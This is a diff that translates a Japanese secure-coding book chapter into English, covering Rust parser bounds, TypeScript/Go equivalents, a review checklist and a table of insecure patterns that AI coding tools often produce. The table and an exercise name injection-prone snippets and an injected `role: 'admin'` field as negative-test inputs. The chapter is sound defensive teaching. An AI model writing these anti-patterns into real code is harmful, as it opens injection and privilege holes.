 pub fn check_validity(not_before: u64, expires_at: u64, now: u64) -> Result<(), ParseError> {
     if now < not_before {
         return Err(ParseError::NotYetValid);
@@ -275,7 +246,7 @@ pub fn check_validity(not_before: u64, expires_at: u64, now: u64) -> Result<(), 
     Ok(())
 }
 
-/// サイズ上限・UTF-8・オーバーフロー・ネスト深度をすべて Err で安全に拒否する
+/// Enforces size, UTF-8, overflow, and depth bounds via Result
 pub fn parse_bounded_count(input: &[u8], current_depth: usize) -> Result<usize, ParseError> {
     if input.len() > MAX_INPUT_BYTES {
         return Err(ParseError::InputTooLarge);
@@ -289,58 +260,54 @@ pub fn parse_bounded_count(input: &[u8], current_depth: usize) -> Result<usize, 
 }
 ```
 
-先頭の `#![forbid(unsafe_code)]` と `deny(clippy::unwrap_used, clippy::expect_used, clippy::panic)` を置いておけば、**将来 AI や開発者がどれほど急いで `.unwrap()` を書いても、コンパイル自体が通らなくなります**。外部時計や I/O をコア内部で読まず引数で受け取る **[[term:sans-io]]** 構造にすれば、そのまま Wasm にコンパイルしてブラウザ内完結処理（第 2 章）へ持ち出せるうえ、期限切れ境界テストが 1 ミリ秒で決定的に走ります。また、非信頼入力パーサ（JSON / XML / 文書等）では「**入力バイト数・ネスト深度・展開後サイズ（ZIP ボム対策）・要素数・処理ステップ数**」の 5 つに必ずハードコード上限を設けます。さらに、**PDF・Office 文書・画像・アーカイブ等の外部ファイルアップロードや文書変換経路**においては、後段のシステムや画面へ渡す前に危険要素（マクロ・埋め込みスクリプト・外部参照等）を取り除いて安全な構造へ再構築する **[[term:cdr]]** を通します（通常の JSON REST API ペイロード全体に CDR を要求する必要はありません）。
+`#![forbid(unsafe_code)]` and `deny(clippy::unwrap_used, clippy::expect_used, clippy::panic)` stop any future `.unwrap()` at compile time. Keeping clocks and I/O outside (**[[term:sans-io]]**) makes cores trivially testable and Wasm-ready. Always enforce **five hard parser bounds** (input bytes, nesting depth, expanded size against zip bombs, element count, and step count), and route untrusted uploaded files (PDF, Office, images, archives) through **[[term:cdr]]** before handing them downstream.
 
-### Rust を使えない既存案件（TypeScript / Go / Java）へどう移植するか
+### Porting the Same Invariants to TypeScript and Go
 
-実務では「既存システムが TypeScript や Go、Java だから Rust には書き換えられない」という相談が必ず出ます。大切なのは言語名ではなく、**同じ不変条件をその言語のコンパイラとリンタへ落とすこと**です。
-
-| Rust での不変条件 | TypeScript / Node.js での相当実装 | Go での相当実装 |
+| Rust Invariant | TypeScript / Node.js Equivalent | Go Equivalent |
 | --- | --- | --- |
-| `unsafe`・`unwrap()` 禁止 | `strict: true`、`noUncheckedIndexedAccess`、`@typescript-eslint/no-non-null-assertion`、Zod で境界パース | `panic` 禁止（Err 返却徹底）、`gosec` / `staticcheck` 必須化 |
-| `VerifiedActor` 型強制 | Branded Types（`type VerifiedActor = { readonly __brand: "VerifiedActor"; ... }`）で生文字列の混入を防止 | 非公開フィールドを持つ struct 型を認証器パッケージからのみ返却 |
-| 定数時間比較 | `crypto.timingSafeEqual`（事前に長さ一致確認＋Buffer 化） | `crypto/subtle.ConstantTimeCompare` |
-| [[term:sans-io]] 時刻注入 | `clock: () => number` 引数または DI インターフェース | `now func() time.Time` または `Clock` インターフェース |
-| 線形時間正規表現 | 入力長上限＋RE2 互換ライブラリ（`re2`）または ReDoS 静的検査 | 標準 `regexp` パッケージ自体が RE2（線形時間保証） |
+| Ban `unsafe` & `unwrap()` | `strict: true`, `noUncheckedIndexedAccess`, `@typescript-eslint/no-non-null-assertion`, Zod at boundaries | Avoid `panic` (always return `error`), enforce `gosec` / `staticcheck` |
+| Typed `VerifiedActor` | Branded types (`__brand: "VerifiedActor"`) blocking raw strings | Unexported-field struct minted solely inside the auth package |
+| Constant-time compare | `crypto.timingSafeEqual` (after length check) | `crypto/subtle.ConstantTimeCompare` |
+| [[term:sans-io]] clock | `clock: () => number` / DI interface | `now func() time.Time` / `Clock` interface |
+| Linear-time regex | Length cap + `re2` / static ReDoS check | Standard `regexp` package (RE2-backed) |
 
-## 5.6 AI 生成コードの 6 大アンチパターンと決定的検証器対応表
+## 5.6 Six Common AI Coding Anti-Patterns Mapped to Verifiers
 
-本章のまとめとして、AI 駆動開発で日常的に混入する 6 大アンチパターンと、それを人間の目視ではなく自動で赤くする検証器の対応を図と表で整理します。
-
-```d2 alt="外部HTTPやファイル入力がインジェクション分離と境界上限検証を通過し、コア処理でSans-IOと型安全と定数時間比較を守り、出力層でDOM安全とStrict-CSPとSRIと非漏えいエラー応答を強制するセキュア実装パイプライン図" caption="図 5.1 入力から出力まで構造で脆弱性を封じる多層実装パイプライン"
+```d2 alt="Secure implementation pipeline flowing from untrusted input bounds and DTO schemas, through injection separation and SSRF guards, into memory-safe Sans-IO core execution, and out through textContent Strict-CSP SRI and safe error responses" caption="Figure 5.1 Multi-layer secure coding pipeline from input to browser output"
 direction: down
 
-in: "1. 非信頼入力境界\nサイズ/深度/要素数上限\nDTO スキーマ (Mass Assignment 防止)"
-sep: "2. 命令との分離 & 外部アクセス制御\nプレースホルダ + 識別子許可リスト\nShell 非経由 / SSRF・DNS Rebinding 検証"
-core: "3. コア実行（型・メモリ安全）\nforbid(unsafe) / panic 禁止 / Sans-IO\n線形時間 regex / 定数時間比較"
-out: "4. 出力・ブラウザ境界\ntextContent / Trusted Types / Strict-CSP\nSHA-384 SRI / CORS 許可リスト / 安全エラー" { shape: cylinder }
+in: "1. Untrusted Input Boundary\nSize / depth / element caps\nStrict DTO schemas (no mass assignment)"
+sep: "2. Separation & Outbound Guards\nPlaceholders + identifier allowlists\nNo shell / SSRF & DNS-rebinding checks"
+core: "3. Core Logic (Type & Memory Safety)\nforbid(unsafe) / no panics / Sans-IO\nLinear regex / constant-time compare"
+out: "4. Output & Browser Boundary\ntextContent / Trusted Types / Strict-CSP\nSHA-384 SRI / CORS allowlist / safe errors" { shape: cylinder }
 
 in -> sep -> core -> out
 ```
 
-| # | AI が書きがちなアンチパターン | なぜ生成されやすいのか | 自動的に赤くする決定的検証器 |
+| # | Frequent AI Anti-Pattern | Why AI Emits It | Deterministic Verifier |
 | --- | --- | --- | --- |
-| 1 | `ORDER BY ${col}`・`exec()`・`innerHTML` の混入 | 最短で動くチュートリアル例が学習データに多いため | ESLint / Semgrep 禁止ルール、SQL 識別子負例テスト、[[term:strict-csp]] |
-| 2 | `Origin` 反射 CORS ＋ `credentials: true` | ローカル開発エラー回避の回答が頻出するため | 悪意ある `Origin` を送って応答ヘッダ欠落を確かめる結合テスト |
-| 3 | `req.body` の ORM 丸渡し（[[term:mass-assignment]]） | ボイラープレートを減らす例が多いため | `role` 等の禁止項目を混ぜて無視・拒否される負例テスト |
-| 4 | `startsWith("https://")` だけの URL 検証・`../` 置換 | 正常系 URL が単純なため | 内部 IP・IPv6 射影・リダイレクト・脱出パスの単体テスト |
-| 5 | バックトラック正規表現・上限なしパーサ・`unwrap()` | テストデータが小さく正常系前提のため | 境界超過・深ネスト・ReDoS 入力テスト、[[term:fuzzing]]、Clippy 禁止属性 |
-| 6 | 通常 `==` 秘密比較・スタックトレース露出 | デバッグのしやすさを優先するため | 定数時間比較規約、エラー応答に内部情報が含まれない負例テスト |
+| 1 | `ORDER BY ${col}`, `exec()`, `innerHTML` | Common in short tutorial snippets | ESLint/Semgrep bans, SQL-identifier negative tests, [[term:strict-csp]] |
+| 2 | Reflected `Origin` CORS + `credentials: true` | Quick fix for local dev errors | Integration test verifying unknown origins omit CORS headers |
+| 3 | Passing `req.body` straight into ORM ([[term:mass-assignment]]) | Less boilerplate | Negative test injecting `role: "admin"` and confirming rejection/ignore |
+| 4 | `startsWith("https://")` URL checks / `../` replace | Happy-path URLs look simple | Unit tests for internal IPs, IPv6-mapped IPv4, redirects, traversal |
+| 5 | Backtracking regex, unbounded parser, `unwrap()` | Small happy-path fixtures | Oversize/deep-nesting/ReDoS tests, [[term:fuzzing]], Clippy lint bans |
+| 6 | Plain `==` on secrets / leaking stack traces | Easier debugging | Constant-time lint/convention, tests asserting redacted error payloads |
 
-## 5.7 事業者向け設計レビュー・受入チェックリスト
+## 5.7 Design Review & Vendor Acceptance Checklist
 
-- [ ] SQL の値だけでなく動的識別子（`ORDER BY` 等）・OS コマンド・テンプレートで**データと命令が分離**されているか。
-- [ ] [[term:cors]] が `Origin` 反射や緩い部分一致にならず、[[term:csrf]] 対策（`SameSite` + `Sec-Fetch-Site` / `Origin` + トークン）と [[term:strict-csp]]・[[term:trusted-types]]・SHA-384 [[term:sri]] が配信・検証されているか（レガシー画面や外部タグがある場合は `Report-Only` 観測 → 認証・管理画面先行厳格化 → `sandbox` iframe 分離で段階導入しているか）。
-- [ ] 全 API 入力が厳格 DTO スキーマで制限され（[[term:mass-assignment]] 防止）、パス隔離・[[term:ssrf]] / [[term:dns-rebinding]] 検証・線形時間正規表現・レート制限・[[term:idempotency]]・非漏えいエラー設計が適用されているか。
-- [ ] 非信頼入力パーサにメモリ安全・パニック禁止・[[term:sans-io]]・定数時間比較・**5 項目上限**（および外部ファイルアップロード・文書変換経路での **[[term:cdr]]**）が適用され、他言語採用時も同等の不変条件がリンタ・型で強制されているか。
+- [ ] Are data and instructions separated across SQL values, dynamic identifiers (`ORDER BY`), OS commands, and templates?
+- [ ] Is [[term:cors]] allowlisted (never reflected), with layered [[term:csrf]] protection (`SameSite` + `Sec-Fetch-Site`/`Origin` + token) and [[term:strict-csp]], [[term:trusted-types]], and SHA-384 [[term:sri]] deployed (or phased via `Report-Only` + `sandbox` iframes on legacy pages)?
+- [ ] Are API inputs parsed via strict DTO schemas (blocking [[term:mass-assignment]]), with path confinement, [[term:ssrf]] / [[term:dns-rebinding]] defenses, linear regex, rate limits, [[term:idempotency]], and safe errors?
+- [ ] Do untrusted parsers enforce memory safety, panic bans, [[term:sans-io]], constant-time comparison, **five hard bounds** (plus **[[term:cdr]]** for uploaded documents/files), and equivalent linter/type invariants in non-Rust stacks?
 
-:::{tip} 実装・レビュー演習 5.1：Webhook 通知＋一覧 API の負例テスト設計
-「外部からアップロードされた JSON 設定ファイルを読み込み、`webhook_url` へ POST 通知する関数」と「`sortBy` を受け取って申請一覧を返す API」を題材に、それぞれの実装が通過すべき**負例テストを合計 7 つ**（サイズ上限、深ネスト、不正プロトコル、内部 IP / IPv6 射影、リダイレクト悪用、動的 `ORDER BY` 注入、許可外フィールド `role: "admin"` 混入）書き出し、期待する拒否ステータスと理由を整理してください。
+:::{tip} Coding & Review Exercise 5.1: Design Seven Negative Tests
+Given (a) a function reading uploaded JSON config and POSTing to `webhook_url`, and (b) an API listing applications sorted by `sortBy`, specify **seven negative tests** covering: oversize input, deep nesting, disallowed scheme, internal/IPv6-mapped IP, redirect abuse, dynamic `ORDER BY` injection, and injected `role: "admin"` field—listing expected status code and failure reason for each.
 :::
 
-## 5.8 参考文献・関連標準
+## 5.8 References & Primary Standards
 
-- OWASP ASVS（Application Security Verification Standard）/ OWASP API Security Top 10（2023）
-- W3C Content Security Policy Level 3 / [Trusted Types]{.index term="Trusted Types" sort="trusted types"} / Subresource Integrity（[SRI]{.index term="SRI (Subresource Integrity)" sort="sri"}）
-- MDN Web Docs: Same-Origin Policy / CORS / HTTP Cookies / CSRF
-- The Rust Reference & Clippy Lints（`forbid(unsafe_code)`, `unwrap_used`, `expect_used`）
+- OWASP ASVS (Application Security Verification Standard) & OWASP API Security Top 10 (2023)
+- W3C Content Security Policy Level 3, [Trusted Types]{.index term="Trusted Types" sort="trusted types"}, and Subresource Integrity ([SRI]{.index term="SRI (Subresource Integrity)" sort="sri"})
+- MDN Web Docs: Same-Origin Policy, CORS, HTTP Cookies, and CSRF
+- The Rust Reference & Clippy Lints (`forbid(unsafe_code)`, `unwrap_used`, `expect_used`)
